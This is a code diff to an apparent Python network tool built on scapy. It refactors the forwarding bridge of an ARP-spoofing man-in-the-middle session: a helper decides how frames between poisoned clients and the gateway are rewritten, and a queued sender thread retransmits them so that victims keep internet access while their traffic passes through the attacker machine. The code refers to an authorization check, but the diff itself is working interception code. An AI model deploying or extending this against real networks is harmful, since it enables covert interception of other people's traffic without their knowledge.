@@ -31,6 +31,7 @@ import sys
 import time
 import random
 import threading
+import queue
 
 _HERE = os.path.dirname(os.path.abspath(__file__))
 
@@ -72,6 +73,40 @@ def _scapy_mac(mac: str) -> str:
     transmits to 30:36:2d:30:64:2d and the spoof is ignored by every client.
     """
     return str(mac).strip().replace("-", ":").lower()
+
+
+def _forward_action(pkt, attacker_mac: str, gateway_mac: str, clients: dict,
+                    attacker_ip: str = ""):
+    """Return (src_mac, dst_mac) for a frame to forward, or None.
+
+    Pure decision helper, so the bridge's loop-prevention/attacker rules can be
+    unit-tested without injecting. The bridge queues the packet and a sender
+    thread calls sendp(), so the sniff thread does not block on the adapter.
+    """
+    from scapy.all import Ether, IP
+    if Ether not in pkt or IP not in pkt:
+        return None
+    eth = pkt[Ether]
+    ip = pkt[IP]
+    atk_s = _scapy_mac(attacker_mac).upper()
+    # Loop prevention: never re-emit a frame we just created.
+    if eth.src.upper() == atk_s:
+        return None
+    # Never forward the monitor's own traffic: that duplicates the host's
+    # download/upload and adds a second path (whole-LAN slowed the host too).
+    if attacker_ip and (ip.src == attacker_ip or ip.dst == attacker_ip):
+        return None
+    gw_s = _scapy_mac(gateway_mac).upper()
+    client_macs_s = {ip_: _scapy_mac(m).upper() for ip_, m in clients.items()
+                     if m and m != "?"}
+    client_mac_set = set(client_macs_s.values())
+    # Upload: a client's frame addressed to us (spoofed gateway) -> gateway.
+    if eth.dst.upper() == atk_s and eth.src.upper() in client_mac_set:
+        return (atk_s, gw_s)
+    # Download: a gateway frame addressed to us (spoofed victim) -> client.
+    if eth.dst.upper() == atk_s and ip.dst in client_macs_s:
+        return (atk_s, client_macs_s[ip.dst])
+    return None
 
 
 def build_spoof(victim_ip: str, victim_mac: str, gateway_ip: str,
@@ -122,53 +157,56 @@ def confirm_authorization(subnet: str) -> bool:
 
 
 def _forward_bridge(gateway_ip: str, gateway_mac: str, clients: dict,
-                    attacker_mac: str, iface, stop_event):
+                    attacker_mac: str, attacker_ip: str, iface, stop_event):
     """Transparent L2 forwarding so poisoned clients keep internet access.
 
-    Runs as a daemon thread during the authorized ARP-spoof session. For every
-    forwarded frame it rewrites ONLY the Ethernet header (src=us, dst=real next
-    hop) and retransmits, leaving IP/MAC payload intact. Loop-prevention drops
-    any frame whose Ethernet src is already us.
-
-    IMPORTANT (bug fixed): scapy's Ether.src / Ether.dst are STRINGS, not bytes.
-    We normalize all MACs to upper-case strings and compare/assign strings, else
-    str == bytes is always False and the bridge forwards nothing (victim offline).
+    Runs as a daemon thread during the authorized ARP-spoof session. The sniff
+    thread classifies each frame with _forward_action and puts it on a bounded
+    queue; a sender thread calls sendp(). That decouples sniffing from the Wi-Fi
+    adapter (the old per-packet sendp in the sniffer added latency/drops) and
+    forwards as far as the adapter allows. Loop-prevention and the monitor's
+    own traffic are handled by _forward_action.
     """
-    from scapy.all import sniff, Ether, IP, sendp
-    atk_s = _scapy_mac(attacker_mac).upper()
-    gw_s = _scapy_mac(gateway_mac).upper()
-    client_macs_s = {ip: _scapy_mac(m).upper() for ip, m in clients.items()
-                     if m and m != "?"}
-    client_mac_set = set(client_macs_s.values())
+    from scapy.all import sniff, Ether, sendp
+    # Bounded queue: if the adapter can't keep up, drop the newest frame
+    # instead of growing memory without bound. It is a burst buffer, not a log.
+    q = queue.Queue(maxsize=20000)
+
+    def _sender():
+        while not (stop_event and stop_event.is_set()):
+            try:
+                fwd = q.get(timeout=0.5)
+            except queue.Empty:
+                continue
+            if stop_event and stop_event.is_set():
+                break
+            try:
+                sendp(fwd, verbose=False, iface=iface)
+            except Exception as e:
+                global _BRIDGE_ERRS
+                if _BRIDGE_ERRS < _BRIDGE_ERR_CAP and "stop" not in str(e).lower():
+                    _BRIDGE_ERRS += 1
+                    print(f"[bridge!] forward error ({_BRIDGE_ERRS}/{_BRIDGE_ERR_CAP}): {e}",
+                          file=sys.stderr)
+
+    sender = threading.Thread(target=_sender, daemon=True)
+    sender.start()
 
     def _cb(pkt):
         try:
-            if Ether not in pkt or IP not in pkt:
+            action = _forward_action(pkt, attacker_mac, gateway_mac, clients,
+                                     attacker_ip)
+            if not action:
                 return
-            eth = pkt[Ether]
-            # loop prevention: ignore frames we just emitted
-            if eth.src.upper() == atk_s:
-                return
-            ip = pkt[IP]
-            dip = ip.dst
-            # After poisoning, both directions arrive addressed to OUR MAC.
-            # Uploads carry a client's Ethernet source; downloads carry a LAN
-            # IP destination. Do NOT test against gateway_ip: a client talks to
-            # the internet host (8.8.8.8, video CDN, ...), not to the gateway.
-            if eth.dst.upper() == atk_s and eth.src.upper() in client_mac_set:
-                fwd = pkt.copy()
-                fwd[Ether].src = atk_s
-                fwd[Ether].dst = gw_s
-                sendp(fwd, verbose=False, iface=iface)
-            elif eth.dst.upper() == atk_s and dip in client_macs_s:
-                fwd = pkt.copy()
-                fwd[Ether].dst = client_macs_s[dip]
-                fwd[Ether].src = atk_s
-                sendp(fwd, verbose=False, iface=iface)
+            fwd = pkt.copy()
+            fwd[Ether].src = action[0]
+            fwd[Ether].dst = action[1]
+            try:
+                q.put_nowait(fwd)
+            except queue.Full:
+                # Sender is behind; drop the newest frame rather than grow.
+                pass
         except Exception as e:
-            # surface bridge failures (e.g., iface vanished) instead of
-            # silently stopping forwarding; cap the count so a dead iface
-            # doesn't flood stderr at 1000 pkt/s.
             global _BRIDGE_ERRS
             if _BRIDGE_ERRS < _BRIDGE_ERR_CAP and "stop" not in str(e).lower():
                 _BRIDGE_ERRS += 1
@@ -219,7 +257,7 @@ def _resolve_scapy_iface(iface):
 
 def run_arpspoof(gateway_ip: str, gateway_mac: str, clients: dict,
                  attacker_mac: str, duration: int = 60, stop_event=None,
-                 iface=None):
+                 iface=None, attacker_ip: str = ""):
     """Live ARP-spoof loop WITH transparent forwarding bridge.
 
     Injects spoofed ARP replies to clients + gateway, forwards their traffic so
@@ -243,7 +281,8 @@ def run_arpspoof(gateway_ip: str, gateway_mac: str, clients: dict,
     # Start transparent forwarding so poisoned clients keep connectivity.
     bridge = threading.Thread(
         target=_forward_bridge,
-        args=(gateway_ip, gateway_mac, clients, attacker_mac, iface, stop_event),
+        args=(gateway_ip, gateway_mac, clients, attacker_mac, attacker_ip,
+                                     iface, stop_event),
         daemon=True)
     bridge.start()
     cycle = 0
@@ -285,6 +324,8 @@ def run_arpspoof(gateway_ip: str, gateway_mac: str, clients: dict,
     finally:
         _STATE["active"] = False
         _restore(clients, gateway_ip, gateway_mac, attacker_mac, iface)
+        if stop_event is not None:
+            stop_event.set()
     return cycle
 
 
